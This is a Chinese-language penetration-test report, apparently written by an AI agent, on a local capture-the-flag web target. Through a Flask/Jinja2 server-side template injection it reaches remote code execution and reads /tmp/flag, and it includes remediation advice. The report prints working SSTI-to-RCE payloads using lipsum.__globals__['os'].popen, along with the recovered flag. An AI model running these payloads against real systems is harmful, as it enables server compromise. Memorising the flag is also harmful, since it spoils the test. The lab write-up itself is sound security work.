@@ -1,0 +1,92 @@
+# 本地 Web 目标渗透测试执行报告：获取 /tmp 隐藏 flag
+
+## 1. 概述
+
+### 1.1 原始需求
+
+用户要求对目标 http://127.0.0.1:32865/ 进行渗透测试，定位并读取隐藏于目标主机 /tmp 目录下的 flag（提示：Hint: /tmp），交付物为 flag 原文及可复现的证据记录（请求、响应、payload、日志），并要求任务开始后优先通过 request_plan_and_execution 生成任务树。
+
+### 1.2 执行计划
+
+任务按"侦察 → 参数发现 → 注入类型判定 → 利用 → 换路验证 → 证据整理"的链路拆解为五个子任务：
+
+- 1-1 读取爬取日志与基线响应采集
+- 1-2 /greet 端点参数面主动探测
+- 1-3 SSTI RCE 利用获取 /tmp flag
+- 1-4 受阻换路与替代侦查分支
+- 1-5 flag 证据链整理与 RISK 记录输出
+
+## 2. 执行过程与结果
+
+### 2.1 任务 1-1：爬取日志读取与基线采集
+
+- 使用 simple_crawler 爬取目标，发现仅 2 个 URL：/ 与 /greet，均返回 HTTP 200，未发现表单、参数或 API 入口，爬取结果日志保存于 /home/djx/yakit-projects/temp/crawler-result-415354597.txt。
+- 通过 do_http_request 采集 /greet 无参数基线：GET /greet 返回 200，响应体 "Hello, !"（8 字节），服务端指纹 Werkzeug/3.0.3 Python/3.9.25。
+- 原始报文留档：http-request-2138050943.txt、http-response-1492445887.txt。
+- 遗留项（/ 首页基线）在 1-2 中补齐。
+
+### 2.2 任务 1-2：参数面探测与 SSTI 确认
+
+- 补发 GET / 基线：200，516 字节，页面为 "SSTI Demo" 表单，唯一输入点 input[name=name] 提交至 /greet（GET），无隐藏链接或 JS 输入点。报文留档：http-request-3572231167.txt、http-response-2909899894.txt。
+- 使用 batch_do_http_request 对 /greet 并行探测 8 组候选参数（name、file、file=/etc/hostname、path、cmd、page、message、text），仅 name 参数回显发生变化（"Hello, test!"），其余均保持基线 "Hello, !"，确认 name 为唯一用户可控输入点。
+- SSTI 验证：GET /greet?name={{7*7}} 响应 "Hello, 49!"，确认 Jinja2 服务端模板注入而非普通字符串回显。报文留档：http-request-474793730.txt、http-response-1107394919.txt。
+- 该漏洞已通过 cybersecurity-risk 落档（HIGH，type=ssti）。
+
+### 2.3 任务 1-4：换路与替代侦查分支
+
+由于利用链并未真正受阻，本任务作为补充侦查快速完成，四条分支均给出否定结论并留档对照证据：
+
+- 浏览器渲染：use_browser 渲染 / 与 /greet?name=BrowserCheck，DOM 正常回显，无 JS 动态行为、无客户端存储、无新输入点。
+- 报错线索：超长输入（298 个字符）回显 200/320 字节无报错泄露；name={{7*'7'}} 回显 "Hello, 7777777!" 进一步佐证 Jinja2；script 标签原样反射无编码。
+- 部署暴露：/robots.txt、/.env、/static/、/console 均 404（统一 207 字节页面），无暴露。
+- 认证载体：所有响应均无 Set-Cookie 或 token，无注入面。
+
+### 2.4 任务 1-3 / 1-5：SSTI RCE 利用与 flag 获取
+
+利用链时序（每步均与基线形成可区分对照）：
+
+1. GET /greet 无参数：基线 "Hello, !"。
+2. GET /greet?name={{7*7}}：回显 "Hello, 49!"，确认 SSTI（RISK HIGH）。
+3. GET /greet?name={{lipsum.__globals__['os'].popen('ls /tmp').read()}}：响应回显 /tmp 目录列表，内容包含 flag 与 tmplyvue_fbcacert.pem，确认任意命令执行。报文留档：http-request-1457844303.txt、http-response-2203768163.txt。
+4. GET /greet?name={{lipsum.__globals__['os'].popen('cat /tmp/flag').read()}}：响应 "Hello, flag{5e88d1bf-228f-4335-a4da-96517cb69114}!"，flag 原文获取。报文留档：http-request-480331557.txt、http-response-2916539982.txt。
+
+flag 原文：
+
+```
+flag{5e88d1bf-228f-4335-a4da-96517cb69114}
+```
+
+RCE 漏洞已通过 cybersecurity-risk 单独落档（CRITICAL，type=rce），包含 payload 原文、完整请求与响应及修复建议。
+
+## 3. 风险结论
+
+| 项目 | 内容 |
+| --- | --- |
+| 目标 | http://127.0.0.1:32865/greet |
+| 风险类型 | 服务端模板注入（SSTI / Jinja2）导致任意命令执行（RCE） |
+| 严重度 | CRITICAL（RCE）/ HIGH（SSTI 本体，已分别独立落档） |
+| 触发参数 | name（唯一可控输入点） |
+| 关键 payload | {{lipsum.__globals__['os'].popen('cat /tmp/flag').read()}} |
+| 影响 | 服务器完全失陷，攻击者可执行任意系统命令、读取任意文件 |
+
+修复建议：禁止将用户输入拼接进模板源字符串再渲染，改用 render_template 上下文变量传参；对 name 参数做白名单与字符校验；评估使用 Jinja2 SandboxedEnvironment；应用进程按最小权限运行。
+
+## 4. 被证伪的假设与否定结论
+
+- LFI 路径读取支线：file 参数不可控，路径穿越 payload 无差异，证伪。
+- 候选参数 file / path / cmd / page / message / text：均与基线无差异，证伪。
+- 浏览器渲染、报错线索、部署暴露、认证载体四条替代侦查分支：均为否定结论并附对照证据。
+
+## 5. 总体结论
+
+本次渗透测试完整达成交付标准。利用链为：爬虫侦察 → 基线对照 → 参数发现（name）→ SSTI 确认（{{7*7}}=49）→ RCE（os.popen 列目录）→ 读取 /tmp/flag。flag 原文为 flag{5e88d1bf-228f-4335-a4da-96517cb69114}，全部关键请求与响应原文已留档，两条独立风险记录（SSTI HIGH、RCE CRITICAL）均已通过 cybersecurity-risk 落库。
+
+## 6. 附件索引
+
+- 爬取日志：/home/djx/yakit-projects/temp/crawler-result-415354597.txt
+- /greet 基线：http-request-2138050943.txt / http-response-1492445887.txt
+- / 首页基线：http-request-3572231167.txt / http-response-2909899894.txt
+- SSTI 验证：http-request-474793730.txt / http-response-1107394919.txt
+- /tmp 目录列举：http-request-1457844303.txt / http-response-2203768163.txt
+- flag 读取：http-request-480331557.txt / http-response-2916539982.txt
+- 各子任务详细过程：工作区目录 task_1-1 至 task_1-5 下的 *_result_summary.txt 与 *_timeline_diff.txt
